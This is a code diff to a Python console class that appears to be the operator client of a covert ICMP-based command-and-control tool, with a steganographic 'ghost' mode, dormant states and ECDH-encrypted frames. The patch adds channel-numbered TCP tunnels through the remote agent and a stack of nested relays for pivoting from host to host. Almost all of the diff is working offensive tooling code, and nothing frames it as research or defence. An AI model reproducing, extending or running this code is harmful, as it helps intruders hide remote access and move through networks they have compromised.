@@ -258,9 +258,7 @@ class Console:
         self._dormant = False
         self._session_key = None
         self._key_epoch = 0
-        self._relay_active = False
-        self._relay_prev_id = None
-        self._relay_prev_session = None
+        self._relay_stack = []
 
     # ── Crypto dispatch ──
 
@@ -618,13 +616,25 @@ class Console:
         else:
             _ok("Executed (no output)")
 
+    def _tunnel_open(self, dest: str) -> int:
+        if not self.send_chunks(dest.encode()):
+            _err("Send destination failed"); return -1
+        payload = self._encrypt(build_frame(VERB_CMD_TUNNEL))
+        reply = self._fast_send_recv(payload)
+        self._advance()
+        if reply is None:
+            _err("Tunnel: no reply"); return -1
+        pt = self._decrypt(reply)
+        if pt is None or pt[0] != VERB_RPL_ACK or pt[1] < 1:
+            _err("Tunnel open failed"); return -1
+        return pt[2]
+
     def do_tunnel(self, dest: str, local_port: int) -> None:
         if self.mode != "fast":
             _err("Tunnel requires fast mode"); return
-        if not self.send_chunks(dest.encode()):
-            _err("Send destination failed"); return
-        if not self.send_cmd(VERB_CMD_TUNNEL):
-            _err("Tunnel open failed"); return
+        ch = self._tunnel_open(dest)
+        if ch < 0:
+            return
 
         srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
@@ -634,9 +644,10 @@ class Console:
             _err(f"Bind failed: {e}"); return
         srv.listen(1)
         srv.settimeout(60)
-        _ok(f"Tunnel open: 127.0.0.1:{local_port} -> {dest}")
+        _ok(f"Tunnel[{ch}] open: 127.0.0.1:{local_port} -> {dest}")
         _info("Waiting for TCP client... (Ctrl+C to close)")
 
+        ch_byte = bytes([ch])
         conn = None
         try:
             conn, addr = srv.accept()
@@ -647,13 +658,14 @@ class Console:
             while True:
                 to_send = b''
                 try:
-                    to_send = conn.recv(FRAME_DATA_MAX)
+                    to_send = conn.recv(FRAME_DATA_MAX - 1)
                     if to_send == b'':
                         break
                 except BlockingIOError:
                     pass
 
-                payload = self._encrypt(build_frame(VERB_CMD_FORWARD, to_send))
+                fwd_data = ch_byte + to_send
+                payload = self._encrypt(build_frame(VERB_CMD_FORWARD, fwd_data))
                 reply = self._fast_send_recv(payload, timeout=3.0)
                 self._advance()
                 if reply is None:
@@ -661,9 +673,9 @@ class Console:
                 pt = self._decrypt(reply)
                 if pt is None:
                     _err("Decrypt failed"); break
-                verb, dlen = pt[0], min(pt[1], FRAME_DATA_MAX) if len(pt) > 1 else (pt[0], 0)
-                if verb == VERB_RPL_DATA and dlen > 0:
-                    conn.sendall(pt[2:2 + dlen])
+                verb, dlen = pt[0], min(pt[1], FRAME_DATA_MAX)
+                if verb == VERB_RPL_DATA and dlen > 1:
+                    conn.sendall(pt[3:2 + dlen])
                     idle = 0
                 elif verb == VERB_RPL_EOF:
                     break
@@ -681,7 +693,7 @@ class Console:
             pass
         finally:
             try:
-                p = self._encrypt(build_frame(VERB_CMD_TCLOSE))
+                p = self._encrypt(build_frame(VERB_CMD_TCLOSE, ch_byte))
                 self._fast_send_recv(p)
                 self._advance()
             except Exception:
@@ -690,13 +702,11 @@ class Console:
                 try: conn.close()
                 except Exception: pass
             srv.close()
-            _info("Tunnel closed")
+            _info(f"Tunnel[{ch}] closed")
 
     def do_relay(self, target_ip: str) -> None:
         if self.mode != "fast":
             _err("Relay requires fast mode"); return
-        if self._relay_active:
-            _err("Relay already active (unrelay first)"); return
         if not self.send_chunks(target_ip.encode()):
             _err("Send target failed"); return
         payload = self._encrypt(build_frame(VERB_CMD_RELAY))
@@ -708,31 +718,31 @@ class Console:
         if pt is None or pt[0] != VERB_RPL_ACK or pt[1] < 2:
             _err("Relay setup failed"); return
         relay_id = (pt[2] << 8) | pt[3]
-        self._relay_prev_id = self.icmp_id
-        self._relay_prev_session = self._session_key
-        self._relay_prev_epoch = self._key_epoch
+        self._relay_stack.append({
+            'icmp_id': self.icmp_id,
+            'session_key': self._session_key,
+            'key_epoch': self._key_epoch,
+        })
         self.icmp_id = relay_id
         self._session_key = None
         self._key_epoch = 0
-        self._relay_active = True
-        _ok(f"Relay active -> {target_ip} (id=0x{relay_id:04x})")
+        depth = len(self._relay_stack)
+        _ok(f"Relay[{depth}] active -> {target_ip} (id=0x{relay_id:04x})")
         _info("Running ECDH handshake with relay target...")
         self.handshake()
 
     def do_unrelay(self) -> None:
-        if not self._relay_active:
+        if not self._relay_stack:
             _err("No relay active"); return
-        self.icmp_id = self._relay_prev_id
-        self._session_key = self._relay_prev_session
-        self._key_epoch = self._relay_prev_epoch
-        self._relay_active = False
-        self._relay_prev_id = None
-        self._relay_prev_session = None
-        self._relay_prev_epoch = 0
+        prev = self._relay_stack.pop()
+        self.icmp_id = prev['icmp_id']
+        self._session_key = prev['session_key']
+        self._key_epoch = prev['key_epoch']
         payload = self._encrypt(build_frame(VERB_CMD_UNRELAY))
         self._fast_send_recv(payload)
         self._advance()
-        _ok("Relay stopped")
+        depth = len(self._relay_stack)
+        _ok(f"Relay stopped (depth={depth})")
 
     # ── Status line ──
 
@@ -740,8 +750,8 @@ class Console:
         mode_tag = f"ghost:0x{self.stego_id:04x}" if self.mode == "ghost" else "fast"
         if self._session_key:
             mode_tag += "+ecdh"
-        if self._relay_active:
-            mode_tag += "+relay"
+        if self._relay_stack:
+            mode_tag += f"+relay×{len(self._relay_stack)}"
         state = f"{C.RED}dormant{C.R}" if self._dormant else f"{C.GRN}active{C.R}"
         return f"{C.DIM}[{C.R}{self.target} {C.DIM}|{C.R} {mode_tag} {C.DIM}|{C.R} {state} {C.DIM}| seq:{self.seq}]{C.R}"
 
